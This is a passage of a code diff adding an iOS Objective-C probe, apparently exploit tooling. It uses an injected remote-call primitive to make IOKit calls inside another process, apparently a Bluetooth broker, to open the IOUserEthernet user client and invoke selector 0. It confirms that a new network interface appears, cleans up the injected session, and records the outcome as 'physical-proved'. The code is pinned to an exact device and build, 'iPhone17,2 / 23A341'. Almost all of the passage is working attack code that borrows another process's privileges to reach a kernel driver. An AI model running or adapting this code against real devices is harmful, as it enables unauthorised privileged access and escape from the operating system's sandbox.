+    uint64_t registerArguments[CND_REMOTE_CALL_REGISTER_ARGUMENT_COUNT] = {
+        remoteConnection,
+        0,
+        0,
+        0,
+        serializedAddress,
+        (uint64_t)CFDataGetLength(serialized),
+        controllerCookieAddress,
+        scalarOutputCountAddress,
+    };
+    uint64_t stackArguments[2] = {0, 0};
+    kern_return_t selectorResult =
+        (kern_return_t)do_remote_call_stable_with_stack_args(
+            CND_BT_BROKER_CALL_TIMEOUT_MS, "IOConnectCallMethod",
+            registerArguments, stackArguments, 2);
+    uint64_t controllerCookie = remote_read64(controllerCookieAddress);
+    uint32_t scalarCountAfter = 0;
+    BOOL scalarCountRead = remote_read(
+        scalarOutputCountAddress, &scalarCountAfter,
+        sizeof(scalarCountAfter));
+    RemoteCallDebugSnapshot afterSelector = {0};
+    (void)remote_call_copy_debug_snapshot(&afterSelector);
+    report[@"selectorCallAttempted"] = @YES;
+    report[@"selectorResult"] = @(selectorResult);
+    report[@"controllerCookie"] =
+        CNDPhysicalBluetoothBrokerHex(controllerCookie);
+    report[@"scalarOutputCountAfter"] = @(scalarCountAfter);
+    report[@"scalarOutputCountRead"] = @(scalarCountRead);
+    report[@"stackArgumentCalls"] = @(afterSelector.stackArgumentCalls);
+    report[@"stackArgumentWordsStaged"] = @(
+        afterSelector.stackArgumentWordsStaged);
+    report[@"stackArgumentFailures"] = @(
+        afterSelector.stackArgumentFailures);
+    report[@"stackArgumentRestoreFailures"] = @(
+        afterSelector.stackArgumentRestoreFailures);
+    report[@"afterSelector"] =
+        CNDPhysicalBluetoothBrokerSnapshotDictionary(&afterSelector);
+    BOOL selectorABIVerified =
+        afterSelector.stackArgumentCalls ==
+            afterStackPreflight.stackArgumentCalls + 1 &&
+        afterSelector.stackArgumentWordsStaged ==
+            afterStackPreflight.stackArgumentWordsStaged + 2 &&
+        afterSelector.stackArgumentFailures ==
+            afterStackPreflight.stackArgumentFailures &&
+        afterSelector.stackArgumentRestoreFailures ==
+            afterStackPreflight.stackArgumentRestoreFailures;
+    selectorDispatched = selectorABIVerified;
+    report[@"selectorInvoked"] = @(selectorDispatched);
+    report[@"selectorDispatched"] = @(selectorDispatched);
+    report[@"selectorStackArgumentABIVerified"] = @(selectorABIVerified);
+    failureStage = @"selector-zero";
+    if (selectorResult != KERN_SUCCESS || controllerCookie == 0 ||
+        !scalarCountRead || scalarCountAfter != 1 ||
+        !selectorABIVerified || !remote_call_current_success()) goto cleanup;
+
+    for (unsigned int poll = 0; poll < CND_BT_SELECTOR_CREATE_POLLS; poll++) {
+        interfacesAfter = CNDPhysicalBluetoothSelectorInterfaces();
+        createdCandidates =
+            CNDPhysicalBluetoothSelectorNewPrefixedInterfaces(
+                beforeIDs, interfacesAfter,
+                report[@"interfaceHardwareAddress"]);
+        if (createdCandidates.count == 1) break;
+        if (poll + 1 < CND_BT_SELECTOR_CREATE_POLLS) {
+            usleep(CND_BT_SELECTOR_POLL_US);
+        }
+    }
+    report[@"interfacesAfterSelector"] = interfacesAfter;
+    report[@"createdInterfaceCandidates"] = createdCandidates;
+    report[@"createdInterfaceCandidateCount"] = @(createdCandidates.count);
+    if (createdCandidates.count == 1) {
+        NSDictionary<NSString *, id> *created = createdCandidates.firstObject;
+        createdRegistryID = [created[@"registryID"]
+            isKindOfClass:NSString.class] ? created[@"registryID"] : nil;
+        createdBSDName = [created[@"bsdName"]
+            isKindOfClass:NSString.class] ? created[@"bsdName"] : nil;
+        createdMACAddress = [created[@"macAddress"]
+            isKindOfClass:NSString.class] ? created[@"macAddress"] : nil;
+    }
+    report[@"createdInterfaceRegistryID"] = createdRegistryID ?: @"";
+    report[@"createdInterfaceBSDName"] = createdBSDName ?: @"";
+    report[@"createdInterfaceHardwareAddress"] = createdMACAddress ?: @"";
+    BOOL interfaceMACMatched = [createdMACAddress isEqualToString:
+        report[@"interfaceHardwareAddress"]];
+    report[@"createdInterfaceHardwareAddressMatched"] = @(interfaceMACMatched);
+    BOOL interfaceCreated = createdRegistryID.length > 0 &&
+        [createdBSDName hasPrefix:@CND_BT_SELECTOR_PREFIX] &&
+        interfaceMACMatched;
+    report[@"interfaceCreationObserved"] = @(interfaceCreated);
+    failureStage = @"interface-creation-observation";
+    if (!interfaceCreated) goto cleanup;
+    failureStage = @"cleanup";
+
+cleanup: {
+        kern_return_t connectionServiceRelease =
+            MACH_PORT_VALID(targetConnectionService)
+            ? (sessionInitialized && remote_call_current_success()
+                ? (kern_return_t)do_remote_call_stable(
+                    CND_BT_BROKER_CALL_TIMEOUT_MS, "IOObjectRelease",
+                    targetConnectionService, 0, 0, 0, 0, 0, 0, 0)
+                : KERN_FAILURE)
+            : (targetConnectionServiceCreated ? KERN_FAILURE : KERN_SUCCESS);
+        report[@"targetConnectionServiceReleaseResult"] = @(
+            connectionServiceRelease);
+
+        kern_return_t connectionClose = MACH_PORT_VALID(remoteConnection)
+            ? (sessionInitialized && remote_call_current_success()
+                ? (kern_return_t)do_remote_call_stable(
+                    CND_BT_BROKER_CALL_TIMEOUT_MS, "IOServiceClose",
+                    remoteConnection, 0, 0, 0, 0, 0, 0, 0)
+                : KERN_FAILURE)
+            : (remoteConnectionCreated ? KERN_FAILURE : KERN_SUCCESS);
+        report[@"remoteConnectionCloseResult"] = @(connectionClose);
+
+        BOOL interfaceRemovalVerified = !selectorDispatched;
+        NSArray<NSDictionary<NSString *, id> *> *interfacesAfterClose = @[];
+        NSArray<NSDictionary<NSString *, id> *> *remainingCandidates = @[];
+        if (selectorDispatched && connectionClose == KERN_SUCCESS) {
+            for (unsigned int poll = 0;
+                 poll < CND_BT_SELECTOR_CLEANUP_POLLS; poll++) {
+                interfacesAfterClose =
+                    CNDPhysicalBluetoothSelectorInterfaces();
+                remainingCandidates =
+                    CNDPhysicalBluetoothSelectorNewPrefixedInterfaces(
+                        beforeIDs, interfacesAfterClose, nil);
+                NSSet<NSString *> *currentIDs =
+                    CNDPhysicalBluetoothSelectorRegistryIDs(
+                        interfacesAfterClose);
+                BOOL exactGone = createdRegistryID.length > 0
+                    ? ![currentIDs containsObject:createdRegistryID]
+                    : remainingCandidates.count == 0;
+                if (exactGone && remainingCandidates.count == 0) {
+                    interfaceRemovalVerified = YES;
+                    break;
+                }
+                if (poll + 1 < CND_BT_SELECTOR_CLEANUP_POLLS) {
+                    usleep(CND_BT_SELECTOR_POLL_US);
+                }
+            }
+        }
+        report[@"interfacesAfterConnectionClose"] = interfacesAfterClose;
+        report[@"remainingCreatedInterfaceCandidates"] = remainingCandidates;
+        report[@"createdInterfaceRemoved"] = @(
+            createdRegistryID.length > 0 && interfaceRemovalVerified);
+        report[@"interfaceCleanupVerified"] = @(interfaceRemovalVerified);
+
+        kern_return_t serviceRelease = MACH_PORT_VALID(remoteService)
+            ? (sessionInitialized && remote_call_current_success()
+                ? (kern_return_t)do_remote_call_stable(
+                    CND_BT_BROKER_CALL_TIMEOUT_MS, "IOObjectRelease",
+                    remoteService, 0, 0, 0, 0, 0, 0, 0)
+                : KERN_FAILURE)
+            : KERN_SUCCESS;
+        report[@"remoteServiceReleaseResult"] = @(serviceRelease);
+
+        int64_t scratchUnmap = remoteScratch && remoteScratch != UINT64_MAX
+            ? (sessionInitialized && remote_call_current_success()
+                ? (int64_t)do_remote_call_stable(
+                    CND_BT_BROKER_CALL_TIMEOUT_MS, "munmap",
+                    remoteScratch, PAGE_SIZE, 0, 0, 0, 0, 0, 0)
+                : -1)
+            : 0;
+        report[@"remoteScratchUnmapResult"] = @(scratchUnmap);
+
+        int destroyResult = sessionInitialized || remote_call_has_local_state()
+            ? destroy_remote_call() : 0;
+        BOOL remoteSessionClosed = !remote_call_has_local_state();
+        report[@"remoteCallDestroyResult"] = @(destroyResult);
+        report[@"remoteSessionClosed"] = @(remoteSessionClosed);
+        report[@"callerPIDAtCompletion"] = @(getpid());
+        report[@"callerIdentityStable"] = @(getpid() == callerPID);
+
+        BOOL effectProved =
+            selectorDispatched &&
+            [report[@"selectorResult"] intValue] == KERN_SUCCESS &&
+            ![report[@"controllerCookie"] isEqualToString:
+                CNDPhysicalBluetoothBrokerHex(0)] &&
+            [report[@"selectorStackArgumentABIVerified"] boolValue] &&
+            [report[@"interfaceCreationObserved"] boolValue];
+        BOOL cleanupComplete =
+            connectionServiceRelease == KERN_SUCCESS &&
+            connectionClose == KERN_SUCCESS && interfaceRemovalVerified &&
+            serviceRelease == KERN_SUCCESS && scratchUnmap == 0 &&
+            destroyResult == 0 && remoteSessionClosed &&
+            getpid() == callerPID;
+        BOOL success = effectProved && cleanupComplete;
+        report[@"selectorZeroInterfaceCreationProved"] = @(effectProved);
+        report[@"cleanupComplete"] = @(cleanupComplete);
+        report[@"bluetoothIOUserEthernetSelectorZeroLifecycleProved"] = @(
+            success);
+        if (success) {
+            report[@"evidenceClass"] = @"physical-proved";
+            report[@"result"] =
+                @"physical-bluetooth-iouserethernet-selector-zero-lifecycle-proved";
+            report[@"failureStage"] = @"";
+        } else {
+            report[@"evidenceClass"] = @"physical-negative";
+            if (bootstrapLivenessFailure) {
+                report[@"result"] = cleanupComplete
+                    ? @"failed-remotecall-bootstrap-liveness"
+                    : @"failed-remotecall-bootstrap-liveness-cleanup";
+            } else {
+                report[@"result"] = cleanupComplete
+                    ? @"failed-bluetooth-iouserethernet-selector-zero"
+                    : @"failed-bluetooth-iouserethernet-selector-zero-cleanup";
+            }
+            report[@"failureStage"] = failureStage ?: @"unknown";
+        }
+    }
+
+    CFRelease(serialized);
+    CNDPhysicalBluetoothSelectorPersist(report);
+    return [report copy];
+}
+
+BOOL CNDPhysicalBluetoothIOUserEthernetSelectorProbeIsSupported(
+    NSString * _Nullable * _Nullable reasonOut)
+{
+    NSString *reason = nil;
+    BOOL supported =
+        CNDPhysicalBluetoothIOUserEthernetBrokerProbeIsSupported(&reason);
+    if (reasonOut) {
+        *reasonOut = supported
+            ? @"Exact physical iPhone17,2 / 23A341 selector-0 target matched."
+            : reason;
+    }
+    return supported;
+}
+
+BOOL CNDPhysicalBluetoothIOUserEthernetSelectorProbeIsRunning(void)
+{
+    return __sync_fetch_and_add(
+        &gCNDPhysicalBluetoothSelectorProbeRunning, 0) != 0;
+}
+
+void CNDPhysicalBluetoothIOUserEthernetSelectorProbeRun(
+    CNDPhysicalBluetoothIOUserEthernetSelectorProbeCompletion completion)
+{
+    if (!__sync_bool_compare_and_swap(
+            &gCNDPhysicalBluetoothSelectorProbeRunning, 0, 1)) {
+        NSDictionary *report = @{
+            @"schema": @CND_BT_SELECTOR_SCHEMA,
+            @"schemaVersion": @2,
+            @"evidenceClass": @"not-run",
+            @"result": @"refused-already-running",
+        };
+        if (completion) completion(report);
+        return;
+    }
+
+    dispatch_async(dispatch_get_global_queue(
+        QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            NSDictionary<NSString *, id> *report =
+                CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce();
+            __sync_lock_release(&gCNDPhysicalBluetoothSelectorProbeRunning);
+            if (completion) {
+                dispatch_async(dispatch_get_main_queue(), ^{
+                    completion(report);
+                });
+            }
+        }
+    });
+}
